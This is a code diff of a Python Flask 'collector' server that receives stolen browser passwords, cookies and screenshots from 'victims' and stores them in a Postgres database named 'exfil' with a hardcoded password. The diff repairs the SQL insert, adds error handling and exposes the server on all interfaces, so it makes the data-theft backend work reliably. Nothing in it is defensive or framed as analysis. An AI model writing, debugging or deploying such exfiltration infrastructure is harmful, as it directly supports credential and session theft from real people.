@@ -1,34 +1,49 @@
-from flask import Flask, request, jsonify
-import psycopg2, base64, sqlite3, os
+from flask import Flask, jsonify, request
+import psycopg2
+import psycopg2.extras
 
 app = Flask(__name__)
-DB_PATH = '/var/lib/postgresql/data/exfil.db'
 
 @app.route('/collect', methods=['POST'])
 def collect():
+    data = request.get_json(silent=True)
+    if not isinstance(data, dict):
+        return jsonify({'status': 'error', 'message': 'invalid JSON'}), 400
+
+    victim = data.get('victim', 'unknown')
+    capture_type = data.get('type', '')
+
     try:
-        data = request.get_json()
-        victim = data.get('victim', 'unknown')
-        ptype = data.get('type', '')
-        
-        # Insert into Postgres
         conn = psycopg2.connect(host='localhost', database='exfil', user='postgres', password='exfil123')
         cur = conn.cursor()
-        
-        if ptype == 'browser_data':
+
+        if capture_type == 'browser_data':
             passwords = data.get('passwords', '{}')
             cookies = data.get('cookies', '{}')
             screenshot = data.get('screenshot', '')
-            
-            cur.execute(f"""
-                INSERT INTO captures (victim, type, passwords, cookies, screenshot, ts) 
+
+            cur.execute("""
+                INSERT INTO captures (victim, type, passwords, cookies, screenshot, ts)
                 VALUES (%s, %s, %s, %s, %s, NOW())
-            """, victim, ptype, passwords, cookies, screenshot)
-        
-        conn.commit()
-        return jsonify({'status': 'ok', 'id': cur.lastrowid})
-    except Exception as e:
-        return jsonify({'status': 'error'})
+                RETURNING id
+            """, (victim, capture_type, psycopg2.extras.Json(passwords),
+                  psycopg2.extras.Json(cookies), screenshot))
+
+            capture_id = cur.fetchone()[0]
+            conn.commit()
+            cur.close()
+            conn.close()
+            return jsonify({'status': 'ok', 'id': capture_id})
+
+        conn.close()
+        return jsonify({'status': 'error', 'message': 'unsupported type'}), 400
+    except psycopg2.Error as exc:
+        app.logger.exception("Database error")
+        return jsonify({'status': 'error', 'message': 'database error'}), 500
+    except Exception:
+        app.logger.exception("Unexpected collector error")
+        return jsonify({'status': 'error', 'message': 'internal error'}), 500
+
 
 if __name__ == '__main__':
-    app.run(host='0.0.0.1', debug=True)
+    app.run(host='0.0.0.0', port=8443, debug=False)
